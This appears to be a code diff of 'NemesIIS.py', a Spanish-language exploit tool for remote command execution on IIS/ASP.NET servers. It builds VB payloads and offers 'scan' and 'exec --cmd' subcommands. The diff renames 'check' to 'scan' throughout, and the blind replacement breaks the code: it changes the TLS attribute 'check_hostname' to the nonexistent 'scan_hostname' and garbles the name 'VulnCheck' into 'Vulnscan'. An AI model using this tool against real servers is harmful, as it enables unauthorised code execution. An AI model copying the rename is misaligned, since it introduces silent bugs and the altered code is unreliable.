@@ -274,7 +274,7 @@ def pct(text):
     return "".join(out)
 
 
-def check_segment(text):
+def scan_segment(text):
     for badch in ("/", "?", "\\", "\r", "\n", "\x00"):
         if badch in text:
             raise ValueError("el payload contiene el carácter prohibido %r" % badch)
@@ -286,7 +286,7 @@ def check_segment(text):
 def payload_lines(kind, colon=True, source="header"):
     head = (":" if colon else "") + RQ + ",1)"
 
-    if kind == "check":
+    if kind == "scan":
         body = [
             "Dim r=HttpContext.Current.Response",
             "r.Write(" + LQ + RCE_PREFIX + RQ
@@ -348,7 +348,7 @@ def _assert_segment(segment, limit):
 
 def _make_segment(body, nonce):
     segment = body + LS + "'" + nonce
-    check_segment(segment)
+    scan_segment(segment)
     return segment
 
 
@@ -441,7 +441,7 @@ def _tls_context(verify):
     if ctx is None:
         ctx = ssl.create_default_context()
         if not verify:
-            ctx.check_hostname = False
+            ctx.scan_hostname = False
             ctx.verify_mode = ssl.CERT_NONE
         _TLS_CONTEXT[bool(verify)] = ctx
     return ctx
@@ -672,7 +672,7 @@ def _send(args, target_rel, nonce, headers, body, technique, tries=2):
 def discover_candidate(args, targets=None, headers=None):
     if targets is None:
         targets = resolve_targets(args)
-    body = payload_text("check", colon=needs_colon(args.technique))
+    body = payload_text("scan", colon=needs_colon(args.technique))
     token = uuid.uuid4().hex
     probe_headers = dict(headers or {})
     probe_headers[TOKEN_HEADER] = token
@@ -734,10 +734,10 @@ def discover_candidate(args, targets=None, headers=None):
 
 
 
-def cmd_check(args):
+def cmd_scan(args):
     nonce = args.nonce or uuid.uuid4().hex[:8]
     token = uuid.uuid4().hex
-    body = payload_text("check", colon=needs_colon(args.technique))
+    body = payload_text("scan", colon=needs_colon(args.technique))
 
     info("target   : %s" % args.target)
     info("técnica  : %s" % args.technique)
@@ -1016,7 +1016,7 @@ def build_parser():
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="Ejemplos:\n"
                "  # Descubrir el candidato y confirmar\n"
-               "  python NemesIIS.py check --target http://192.0.2.10\n"
+               "  python NemesIIS.py scan --target http://192.0.2.10\n"
                "\n"
                "  # Ejecutar comando: descubre el candidato y lo cachea automáticamente\n"
                "  python NemesIIS.py exec  --target http://192.0.2.10 --cmd whoami\n"
@@ -1034,7 +1034,7 @@ def build_parser():
         p.add_argument("--technique", choices=("universal", "page", "page-cookieless"),
                        default="universal",
                        help="universal=página de WinSxS (no requiere página existente); "
-                            "page=estilo VulnCheck (requiere página VB existente, limitada por maxUrlLength); "
+                            "page=estilo Vulnscan (requiere página VB existente, limitada por maxUrlLength); "
                             "page-cookieless=página VB existente + sesión sin cookie (recomendado)")
         p.add_argument("--page", help="página usada por la técnica page, p. ej. /v.aspx")
         p.add_argument("--page-path", help="ruta relativa de página usada por universal, p. ej. "
@@ -1071,9 +1071,9 @@ def build_parser():
                        help="ruta de la caché de candidatos "
                             "(por defecto .nemesiis_cache junto al script)")
 
-    p_check = sub.add_parser("check", help="verificar si la vulnerabilidad existe")
-    common(p_check)
-    p_check.set_defaults(func=cmd_check)
+    p_scan = sub.add_parser("scan", help="verificar si la vulnerabilidad existe")
+    common(p_scan)
+    p_scan.set_defaults(func=cmd_scan)
 
     p_exec = sub.add_parser("exec", help="ejecutar un comando")
     common(p_exec)
